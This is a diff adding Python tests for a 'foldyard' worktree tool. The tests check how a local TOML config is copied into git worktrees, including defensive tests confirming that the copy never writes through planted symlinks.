+    (fake_main["main"] / "foldyard.local.toml").write_text(local)
+    _adopt_main(fake_main, SHARED)
+
+
+def test_add_gives_the_worktree_mains_adopted_local_toml(fake_main, monkeypatch, capsys):
+    _adopt_main_with_local(fake_main)
+    (fake_main["main"] / "foldyard.local.toml").write_text("# main's tree, edited since\n")
+    _no_prompt(monkeypatch)
+
+    assert worktree.add("feat") == 0
+
+    assert (fake_main["wt_root"] / "feat" / "foldyard.local.toml").read_text() == LOCAL
+    assert _wt_adopted("feat")  # identical to main's adopted copy: no prompt
+    assert "foldyard.local.toml" in capsys.readouterr().out
+
+
+def test_the_local_toml_is_there_before_the_projects_init_script_runs(fake_main, monkeypatch):
+    # Then a script that copies main's tree file (Tangible's does) finds it present and skips.
+    _adopt_main_with_local(fake_main)
+    seen: list[bool] = []
+    monkeypatch.setattr(
+        worktree,
+        "_init_in_yard",
+        lambda _m, wt_dir: seen.append((wt_dir / "foldyard.local.toml").exists()) or 0,
+    )
+
+    assert worktree.add("feat") == 0
+    assert seen == [True]
+
+
+def test_registering_gives_a_worktree_mains_local_toml(fake_main):
+    # A box-made worktree: no init script ever ran for it.
+    _adopt_main_with_local(fake_main)
+    wt = _existing_git_worktree(fake_main, "old")
+    (wt / "foldyard.toml").write_text(SHARED)
+
+    assert worktree.add("old", assume_yes=True) == 0
+    assert (wt / "foldyard.local.toml").read_text() == LOCAL
+
+
+@pytest.mark.parametrize("via", ["register", "init"])
+def test_a_local_toml_already_in_the_worktree_is_kept(fake_main, via):
+    _adopt_main_with_local(fake_main)
+    wt = _existing_git_worktree(fake_main, "old")
+    (wt / "foldyard.local.toml").write_text("# mine\n")
+    if via == "register":
+        assert worktree.add("old", assume_yes=True) == 0
+    else:
+        assert worktree.init_config("old") == 0
+    assert (wt / "foldyard.local.toml").read_text() == "# mine\n"
+
+
+def test_main_with_no_adopted_local_toml_gives_none(fake_main):
+    _adopt_main(fake_main, SHARED)
+    (fake_main["main"] / "foldyard.local.toml").write_text(LOCAL)  # in main's tree, not adopted
+    assert worktree.add("feat") == 0
+    assert not (fake_main["wt_root"] / "feat" / "foldyard.local.toml").exists()
+
+
+@pytest.mark.parametrize("target_exists", [True, False])
+def test_the_local_copy_never_writes_through_a_link_the_box_planted(
+    fake_main, tmp_path, target_exists
+):
+    # A dangling link is the sharper one: a write through it creates a file of yours.
+    _adopt_main_with_local(fake_main)
+    wt = _existing_git_worktree(fake_main, "old")
+    target = tmp_path / "zshrc"
+    if target_exists:
+        target.write_text("mine\n")
+    (wt / "foldyard.local.toml").symlink_to(target)
+
+    assert worktree.init_config("old") == 0
+    assert (target.read_text() == "mine\n") if target_exists else not target.exists()
+
+
+def test_the_local_copy_never_writes_through_a_worktree_dir_the_box_replaced(fake_main, tmp_path):
+    _adopt_main_with_local(fake_main)
+    assert worktree.add("feat") == 0
+    wt = fake_main["wt_root"] / "feat"
+    elsewhere = tmp_path / "elsewhere"
+    elsewhere.mkdir()
+    shutil.rmtree(wt)
+    wt.symlink_to(elsewhere)
+
+    worktree.init_config("feat")
+    assert list(elsewhere.iterdir()) == []
+
+
+def test_a_worktree_adopted_before_it_had_keyless_is_seeded_once_it_does(
+    fake_main, monkeypatch, capsys
+):
+    """The case that met the refusal: a worktree adopted with no foldyard.local.toml (so no
+    keyless, so its first adoption seeded nothing). `fy worktree init` copies main's file, and the
+    adoption that brings keyless in mirrors main's posture as a first adoption would — or its box
+    comes up with claude off and every request gets a 401."""
+    from foldyard import cli, devmode
+
+    monkeypatch.setattr(stack, "_hashed_offset", lambda name: 7)
+    _adopt_main_with_local(fake_main)
+    with config.using(devmode.worktree_config("")):
+        devmode.set_mode({"claude": "on"}, reconcile=False)
+    with monkeypatch.context() as m:  # made and adopted as before this fix: no local copy
+        m.setattr(worktree, "_local_copy", lambda *_a: None)
+        m.setattr(worktree, "_stdin_is_tty", lambda: True)
+        m.setattr("builtins.input", lambda q="": "a")
+        assert worktree.add("feat") == 0
+    assert _wt_adopted("feat") and _wt_posture() is None
+
+    assert worktree.init_config("feat") == 0
+    monkeypatch.setenv("WORKTREE", "feat")
+    cli.config_adopt()
+
+    posture = _wt_posture()
+    assert posture is not None and posture["claude"] == "on"
+    assert "seeded keyless mode from main: claude=on" in capsys.readouterr().err
+
+
+def test_add_reviews_a_config_main_adopted_before_it_had_to_parse(fake_main, monkeypatch, capsys):
+    """Main's adopted copy predates the refusal of a file that doesn't parse, and the branch's is
+    the same bytes: adopting it on main's say-so is refused, and the review explains why rather
+    than the add reporting it couldn't offer the config at all."""
+    from foldyard import configpin
+
+    with monkeypatch.context() as m:
+        m.setattr(configpin, "_refuse_unparseable", lambda *_a: None)
+        _adopt_main(fake_main, "# team \x01\n" + TOML)
+
+    assert worktree.add("feat") == 0
+    assert not _wt_adopted("feat")
+    err = capsys.readouterr().err
+    assert "doesn't parse" in err
+    assert "couldn't offer" not in err
